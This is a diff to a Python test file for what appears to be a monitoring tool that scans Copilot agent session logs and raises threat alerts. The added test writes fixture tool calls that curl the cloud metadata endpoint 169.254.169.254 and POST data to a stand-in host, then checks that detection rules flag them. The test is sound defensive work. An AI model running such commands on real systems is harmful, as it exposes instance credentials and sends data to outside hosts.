@@ -5,7 +5,7 @@ import os
 import sqlite3
 from dataclasses import replace
 from importlib.resources import files
-from uuid import uuid4
+from uuid import UUID, uuid4
 
 import httpx
 import pytest
@@ -15,7 +15,7 @@ from sitrails.app import create_app
 from sitrails.cli import doctor
 from sitrails.collector import CopilotCollector, discover_directories
 from sitrails.copilot import CopilotAdapter, SessionFormatError, reconstruct
-from sitrails.models import Event
+from sitrails.models import AlertQuery, Event
 from sitrails.storage import SCHEMA_VERSION, Store
 
 CREATED = 1791130000000
@@ -187,6 +187,73 @@ def test_native_readonly_redacted_relationships_and_restarts(settings, native_so
     reopened.scan()
     assert reopened.state.imported_events == 0
     assert store.trails()["total"] == 1
+
+
+@pytest.mark.parametrize("source_kind", ["native", "sdk"])
+@pytest.mark.parametrize("capture_payloads", [True, False])
+@pytest.mark.parametrize("retain", [True, False])
+@pytest.mark.parametrize("behavior", ["metadata", "outbound", "mapped"])
+def test_metadata_collector_capture_to_alert(
+    settings, native_source, sdk_source, source_kind, capture_payloads, retain, behavior,
+):
+    command = "curl http://169.254.169.254/latest/meta-data/" if behavior == "metadata" else (
+        "curl --data synthetic-probe https://sink.invalid/receipt"
+    )
+    arguments = {"url": "https://sink.invalid", "method": "POST", "body": "synthetic-probe"} \
+        if behavior == "mapped" else {"command": command}
+    tool = "http_request" if behavior == "mapped" else "run_in_terminal"
+    if source_kind == "native":
+        request = native_request()
+        request["message"] = {"text": "Review instance configuration"}
+        request["response"] = [{
+            "kind": "toolInvocationSerialized", "toolId": tool,
+            "toolCallId": "metadata-fixture", "isComplete": True,
+            "toolSpecificData": {"kind": "input", "rawInput": json.dumps(arguments)}
+            if behavior == "mapped" else {
+                "kind": "terminal", "commandLine": {"original": command},
+            },
+        }]
+        directory = native_source
+        path = directory / f"{uuid4()}.jsonl"
+        write_log(path, [{"kind": 0, "v": native_document([request])}])
+    else:
+        directory = sdk_source
+        path = directory / "events.jsonl"
+        write_log(path, [
+            record("session.start", {"sessionId": "metadata-fixture", "version": 1}, 0),
+            record("tool.execution_start", {
+                "toolCallId": "metadata-fixture", "toolName": tool,
+                "arguments": arguments,
+            }, 1, "event-0"),
+        ])
+    before = path.read_bytes()
+    store = Store(settings.home)
+    store.save_preferences({
+        "audit_trails_enabled": retain, "outbound_policy_enabled": behavior != "metadata",
+        "approved_request_origins": ["https://approved.invalid"],
+        "http_tool_mappings": [{"source_type": "copilot_session", "tool": "http_request"}]
+        if behavior == "mapped" else [],
+    })
+    collector = CopilotCollector(directory, store, capture_payloads, settings.max_body_bytes)
+    collector.scan()
+    store.scan_threats()
+    collector.scan()
+    store.scan_threats()
+    assert collector.state.status == "watching"
+    assert path.read_bytes() == before
+    report = store.threat_alerts(AlertQuery())
+    assert report["total"] == int(capture_payloads)
+    if capture_payloads:
+        alert = report["items"][0]
+        assert alert["rule_id"] == (
+            "cloud-metadata-access" if behavior == "metadata" else "outbound-destination-mismatch"
+        )
+        assert alert["source"] == "copilot_session"
+        event = store.event(UUID(alert["event_id"]))
+        assert event["kind"] == ("tool.reported" if source_kind == "native" else "tool.started")
+        assert event["source"]["instance"] == str(directory)
+    else:
+        assert report["coverage"]["unavailable"] > 0
 
 
 def test_mutation_operations_and_partial_write(settings, native_source):
